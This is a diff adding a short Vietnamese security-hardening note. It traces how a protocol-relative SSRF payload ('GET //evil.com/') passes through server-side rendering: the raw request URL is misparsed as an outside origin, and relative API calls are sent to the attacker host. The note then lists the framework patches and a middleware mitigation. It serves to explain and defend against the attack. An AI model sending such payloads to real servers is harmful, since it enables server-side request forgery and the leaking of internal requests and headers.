@@ -1,0 +1,14 @@
+# KỊCH BẢN — đường đi payload SSRF //evil.com/ qua tầng SSR: req.url thô vào renderApplication → PlatformServerLocation parse nhầm origin → HttpClient relative tự gọi attacker → hai bản vá 22.0.x/22.1.4 chặn; middleware vẫn là lớp cuối.
+# (README mục "Flow một request SSR độc hại", folder 9_security-hardening; ví dụ middleware xem examples/02)
+
+Attacker: GET //evil.com/
+
+1. Web server nhận req.url = "//evil.com/" (browser coi là relative?)
+   → truyền thẳng vào renderApplication({ url })
+2. PlatformServerLocation parse URL → hostname = evil.com
+3. App trong SSR gọi API bằng đường dẫn relative
+   → HttpClient giải thành //evil.com/api → server tự gọi attacker
+   = SSRF (server-side request forgery), có thể kèm header nội bộ
+4. Bản vá 22.0.x: parseUrl chặn backslash/protocol-relative
+   Bản vá 22.1.4: unicode-whitespace không còn làm lệch resolution
+5. Bạn vẫn nên tự strip leading slash ở middleware (ví dụ 02)
